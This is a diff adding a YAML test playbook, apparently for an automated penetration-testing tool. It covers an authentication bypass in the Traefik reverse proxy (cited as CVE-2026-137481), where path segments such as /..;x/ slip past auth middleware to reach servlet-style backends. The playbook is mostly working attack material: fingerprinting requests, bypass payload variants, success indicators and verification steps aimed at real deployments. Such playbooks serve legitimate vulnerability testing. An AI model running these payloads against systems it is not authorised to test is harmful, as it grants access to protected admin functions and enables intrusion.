@@ -1,0 +1,158 @@
+schema_version: "1.1.0"
+id: traefik-sanitizepath-dot-segment-param-bypass
+title: "Traefik sanitizePath leaves /..;x/ unresolved: skip router auth middleware (CVE-2026-137481, Nov 2026)"
+summary: >
+  Traefik's sanitizePath option (on by default) resolves "..", "." and duplicate slashes
+  before routing, but before 2.11.62 / 3.7.18 it left dot-segments that carry a path
+  parameter (/..;x/) untouched. Routers and their middlewares match that unresolved path,
+  and Traefik forwards it unchanged. When one backend that strips path parameters (servlet
+  containers, Spring, Jetty, Undertow) sits behind both an open router and a router
+  protected by an auth middleware, /open/..;x/protected matches the open router and the
+  backend resolves it to /protected. Published 12 Nov 2026 (GHSA-cp28-5662-543f).
+category: web-appsec
+tags: [traefik, reverse-proxy, path-normalization, authz-bypass, path-parameters, cve-2026]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when Traefik fronts the target and refuses a path with an auth middleware
+    (basicAuth, digestAuth, forwardAuth, an IP allowlist) while other paths reach what looks
+    like the same backend without it.
+  required_signals:
+    - web.response.fingerprint.traefik
+    - access_control.function_level.enforced_at_edge
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: protected_path
+    type: string
+    description: A path Traefik refuses (401/403 from the middleware), e.g. /admin/settings.
+  - name: open_prefix
+    type: string
+    description: A path prefix Traefik forwards without that middleware, served by the same backend.
+
+workflow_start: fingerprint-traefik
+steps:
+  - id: fingerprint-traefik
+    intent: >
+      Confirm Traefik and, if possible, its version. Its basicAuth/digestAuth challenge
+      uses realm="traefik" by default; its own 404 for unrouted paths is the plain-text
+      "404 page not found". The version shows on the API/dashboard (/api/version,
+      /dashboard/) when that entry point is exposed; otherwise assume unknown and test.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/admin   expect: 401 + WWW-Authenticate: Basic realm=\"traefik\""
+      - "GET {{TARGET_URL}}/api/version   (exposed dashboards only: {\"Version\":\"3.7.17\",...})"
+    success_indicators:
+      - kind: http
+        status: 401
+        match: "WWW-Authenticate: (Basic|Digest) realm=\"traefik\""
+        confidence: high
+    pivots:
+      on_success: [map-protected-routers]
+      on_failure: [done-negative]
+
+  - id: map-protected-routers
+    intent: >
+      Find a protected path and an open prefix that reach the SAME backend: identical error
+      formats, headers, framework fingerprints or session cookies (JSESSIONID suggests a
+      servlet container, which strips path parameters). Read any index, docs or links first.
+    impact: read_only
+    consumes: [TARGET_URL]
+    captures:
+      - name: protected_path
+        from: derived
+      - name: open_prefix
+        from: derived
+    pivots:
+      on_completion: [baseline-control]
+
+  - id: baseline-control
+    intent: >
+      Confirm the refusal and that plain traversal is resolved by sanitizePath (these are
+      controls, not bypasses): the protected path, {{open_prefix}}/../ and %2e%2e forms
+      should all get the middleware's 401/403.
+    impact: read_only
+    consumes: [protected_path, open_prefix]
+    payloads:
+      - "GET {{protected_path}}   expect: 401/403"
+      - "GET {{open_prefix}}/../{{protected_path}}   and   {{open_prefix}}/%2e%2e/{{protected_path}}   expect: 401/403 (sanitizePath resolves these)"
+    success_indicators:
+      - kind: http
+        status: 401
+        match: "refused by the middleware"
+        confidence: high
+    pivots:
+      on_success: [dot-segment-params]
+      on_failure: [done-negative]
+
+  - id: dot-segment-params
+    intent: >
+      Put a path parameter on the dot-segment so sanitizePath leaves it in place: the
+      request still starts with the open prefix for Traefik's router, and the backend strips
+      ";x" and resolves "..". Send the path raw (curl --path-as-is or a raw client).
+    impact: noisy
+    consumes: [protected_path, open_prefix]
+    payloads:
+      - "GET {{open_prefix}}/..;x{{protected_path}}   e.g. /public/..;x/admin/settings"
+      - "GET {{open_prefix}}/..;{{protected_path}}   (empty parameter)   |   ..;jsessionid=1"
+      - "Deeper prefixes: {{open_prefix}}/a/..;x/..;x{{protected_path}}   ;   single dot: {{open_prefix}}/.;x/..{{protected_path}}"
+      - "Encoded dots keep working: {{open_prefix}}/%2e%2e;x{{protected_path}}"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the PROTECTED handler's content (compare with the authenticated response), where the plain path got 401/403"
+        confidence: high
+        note: >
+          Read the body, not the status: an encoded semicolon (..%3bx) also returns 200 on
+          patched versions, but from the OPEN handler, because servlet backends do not treat
+          %3B as a parameter delimiter. A 401/403 means the router saw through it (patched,
+          2.11.62 / 3.7.18 / 3.8.0-rc.2 or later).
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Repeat on a second protected path, and show the plain path is still refused, so the
+      result is the router-vs-backend differential and not a misconfigured open route.
+    impact: read_only
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "protected content via /..;x/, refusal without it"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - Traefik routed /..;x/ by the open prefix and the backend resolved it to a protected path.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - not Traefik, a patched release, sanitizePath disabled with a different
+      outcome, or a backend that does not strip path parameters (or is not shared).
+    impact: read_only
+    notes: >
+      Affected (from the advisory): Traefik v2 up to 2.11.61 (fixed 2.11.62), v3.0.0 to
+      3.7.17 (fixed 3.7.18), 3.8.0-rc.1 (fixed 3.8.0-rc.2). 3.0 to 3.6 are end of life and
+      will not be patched. The fix resolves "..", "." and empty segments that carry path
+      parameters before dot-segment removal when sanitizePath is enabled.
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/traefik-sanitizepath-dot-segment-param-bypass.lab.mjs
+  date: "2026-12-06"
+  source: "https://github.com/traefik/traefik/security/advisories/GHSA-cp28-5662-543f"
+
+references:
+  - "https://github.com/traefik/traefik/security/advisories/GHSA-cp28-5662-543f (CVE-2026-137481, published 2026-11-12)"
+  - "CWE-22, CWE-436 (Interpretation Conflict)"
